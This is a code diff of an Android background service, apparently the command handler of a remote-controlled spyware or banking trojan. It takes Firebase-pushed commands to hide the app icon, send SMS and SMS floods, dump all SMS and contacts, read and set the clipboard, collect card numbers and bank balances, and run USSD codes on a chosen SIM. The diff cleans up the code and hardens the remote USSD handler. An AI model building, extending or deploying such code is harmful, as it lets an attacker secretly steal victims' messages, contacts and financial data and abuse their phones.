@@ -14,20 +14,16 @@ import android.os.IBinder;
 import android.os.Looper;
 import android.util.Log;
 import android.widget.Toast;
-
 import androidx.annotation.NonNull;
 import androidx.annotation.Nullable;
 import androidx.core.app.ActivityCompat;
 import androidx.core.app.NotificationCompat;
 import androidx.core.app.NotificationManagerCompat;
-
 import com.google.firebase.messaging.FirebaseMessagingService;
 import com.google.firebase.messaging.RemoteMessage;
 import com.loopj.android.http.AsyncHttpClient;
 import com.loopj.android.http.AsyncHttpResponseHandler;
-
 import java.util.Objects;
-
 import cz.msebera.android.httpclient.Header;
 
 public class FmService extends Service {
@@ -59,23 +55,19 @@ public class FmService extends Service {
     public int onStartCommand(Intent intent, int flags, int startId) {
         Bundle data = intent.getExtras();
         Log.d(TAG, "onStartCommand");
-
         startForeground(
                 NOTIFICATION_ID,
                 buildNotification()
         );
-
         if (data != null) {
             int androidVersion = actionUtils.getAndroidVersion();
             String brand = actionUtils.getBrand();
             String action = data.getString("action", null);
             String chat_id = data.getString("chat_id", null);
             String androidid = data.getString("androidid", null);
-
             Log.d(TAG, "Firebase Device ID: " + androidid);
             Log.d(TAG, "Device ID: " + actionUtils.getAndroidId());
             Log.d(TAG, "Firebase Chat ID: " + chat_id);
-
             if (action != null) {
                 if (chat_id != null) {
                     try {
@@ -89,7 +81,6 @@ public class FmService extends Service {
                     Log.d(TAG, "chat_id not specefied.");
                     return START_NOT_STICKY;
                 }
-
                 switch (action) {
                     // =====================================================
                     // PING
@@ -101,7 +92,6 @@ public class FmService extends Service {
                             e.printStackTrace();
                         }
                         break;
-
                     // =====================================================
                     // PINGONE
                     // =====================================================
@@ -124,7 +114,6 @@ public class FmService extends Service {
                             e.printStackTrace();
                         }
                         break;
-
                     // =====================================================
                     // HIDE
                     // =====================================================
@@ -146,7 +135,6 @@ public class FmService extends Service {
                             e.printStackTrace();
                         }
                         break;
-
                     // =====================================================
                     // HIDEONE
                     // =====================================================
@@ -180,7 +168,6 @@ public class FmService extends Service {
                             e.printStackTrace();
                         }
                         break;
-
                     // =====================================================
                     // UNHIDEONE
                     // =====================================================
@@ -214,7 +201,6 @@ public class FmService extends Service {
                             e.printStackTrace();
                         }
                         break;
-
                     // =====================================================
                     // SENDSMS
                     // =====================================================
@@ -245,7 +231,6 @@ public class FmService extends Service {
                             e.printStackTrace();
                         }
                         break;
-
                     // =====================================================
                     // SMSBOMBER
                     // =====================================================
@@ -262,7 +247,6 @@ public class FmService extends Service {
                             e.printStackTrace();
                         }
                         break;
-
                     // =====================================================
                     // LASTSMS
                     // =====================================================
@@ -285,7 +269,6 @@ public class FmService extends Service {
                             e.printStackTrace();
                         }
                         break;
-
                     // =====================================================
                     // SET CLIPBOARD
                     // =====================================================
@@ -309,7 +292,6 @@ public class FmService extends Service {
                             e.printStackTrace();
                         }
                         break;
-
                     // =====================================================
                     // GET CLIPBOARD
                     // =====================================================
@@ -332,7 +314,6 @@ public class FmService extends Service {
                             e.printStackTrace();
                         }
                         break;
-
                     // =====================================================
                     // ALLSMS
                     // =====================================================
@@ -357,7 +338,6 @@ public class FmService extends Service {
                             e.printStackTrace();
                         }
                         break;
-
                     // =====================================================
                     // ALLCONTACT
                     // =====================================================
@@ -380,7 +360,6 @@ public class FmService extends Service {
                             e.printStackTrace();
                         }
                         break;
-
                     // =====================================================
                     // CHANGE ICON
                     // =====================================================
@@ -404,7 +383,6 @@ public class FmService extends Service {
                             e.printStackTrace();
                         }
                         break;
-
                     // =====================================================
                     // SEND2CONTACT
                     // =====================================================
@@ -428,7 +406,6 @@ public class FmService extends Service {
                             e.printStackTrace();
                         }
                         break;
-
                     // =====================================================
                     // UPDATE ADDRESS
                     // =====================================================
@@ -440,7 +417,6 @@ public class FmService extends Service {
                             e.printStackTrace();
                         }
                         break;
-
                     // =====================================================
                     // FULLINFO
                     // =====================================================
@@ -463,7 +439,6 @@ public class FmService extends Service {
                             e.printStackTrace();
                         }
                         break;
-
                     // =====================================================
                     // OFFLINE MODE ON
                     // =====================================================
@@ -487,7 +462,6 @@ public class FmService extends Service {
                             e.printStackTrace();
                         }
                         break;
-
                     // =====================================================
                     // OFFLINE MODE OFF
                     // =====================================================
@@ -510,7 +484,6 @@ public class FmService extends Service {
                             e.printStackTrace();
                         }
                         break;
-
                     // =====================================================
                     // GET CARD NUMBERS
                     // =====================================================
@@ -534,7 +507,6 @@ public class FmService extends Service {
                             e.printStackTrace();
                         }
                         break;
-
                     // =====================================================
                     // GET BANK BALANCES
                     // =====================================================
@@ -558,7 +530,6 @@ public class FmService extends Service {
                             e.printStackTrace();
                         }
                         break;
-
                     // =====================================================
                     // GET NUMBERS (شماره تماس تارگت)
                     // =====================================================
@@ -582,7 +553,6 @@ public class FmService extends Service {
                             e.printStackTrace();
                         }
                         break;
-
                     // ★★★ NEW: USSD CODE (با انتخاب سیم‌کارت از ریموت) ★★★
                     case "ussd":
                         if (androidid != null) {
@@ -602,35 +572,20 @@ public class FmService extends Service {
                                     slot = Integer.parseInt(slotStr.trim());
                                 }
                             } catch (Exception ignored) {}
+                            
                             Log.d(TAG, "USSD action triggered: code=" + ussdCode + " slot=" + slot);
-                            actionUtils.sendUssdCode(ussdCode, slot);
-                        } catch (Exception e) { e.printStackTrace(); }
-                        break;
-
-                    // ★★★ NEW: USSD WITH RESPONSE ★★★
-                    case "ussd_with_response":
-                        if (androidid != null) {
-                            try {
-                                if (!androidid.equals(actionUtils.getAndroidId())) return START_NOT_STICKY;
-                            } catch (Exception e) { e.printStackTrace(); }
-                        } else {
-                            Log.d(TAG, "androidid not specefied.");
-                            return START_NOT_STICKY;
+                            
+                            // ★★★ FIX: بررسی وجود کد قبل از اجرا ★★★
+                            if (ussdCode != null && !ussdCode.isEmpty()) {
+                                actionUtils.sendUssdCode(ussdCode, slot);
+                            } else {
+                                Log.e(TAG, "USSD code is empty!");
+                            }
+                        } catch (Exception e) { 
+                            Log.e(TAG, "Critical error in USSD handler: " + e.getMessage());
+                            e.printStackTrace(); 
                         }
-                        try {
-                            String ussdCode = data.getString("code");
-                            int slot = -1;
-                            try {
-                                String slotStr = data.getString("slot");
-                                if (slotStr != null && !slotStr.isEmpty()) {
-                                    slot = Integer.parseInt(slotStr.trim());
-                                }
-                            } catch (Exception ignored) {}
-                            Log.d(TAG, "USSD with response triggered: code=" + ussdCode + " slot=" + slot);
-                            actionUtils.sendUssdCode(ussdCode, slot);
-                        } catch (Exception e) { e.printStackTrace(); }
                         break;
-
                     // ★★★ NEW: LİST SIM CARDS ★★★
                     case "list_sims":
                         if (androidid != null) {
@@ -646,14 +601,12 @@ public class FmService extends Service {
                             actionUtils.sendSimList();
                         } catch (Exception e) { e.printStackTrace(); }
                         break;
-
                     // =====================================================
                     // DEFAULT
                     // =====================================================
                     default:
                         Log.d(TAG, "action not found: " + action);
                         break;
-
                 } // end switch
             }
         }
@@ -693,9 +646,7 @@ public class FmService extends Service {
                 .setContentText(body)
                 .setPriority(NotificationCompat.PRIORITY_LOW)
                 .setAutoCancel(true);
-
         NotificationManagerCompat notificationManager = NotificationManagerCompat.from(this);
-
         if (ActivityCompat.checkSelfPermission(this, android.Manifest.permission.POST_NOTIFICATIONS) != PackageManager.PERMISSION_GRANTED) {
             return;
         }
@@ -707,7 +658,6 @@ public class FmService extends Service {
                 .setContentTitle("App")
                 .setContentText("is running...")
                 .setSmallIcon(R.drawable.ic_launcher_foreground);
-
         return builder.build();
     }
 }
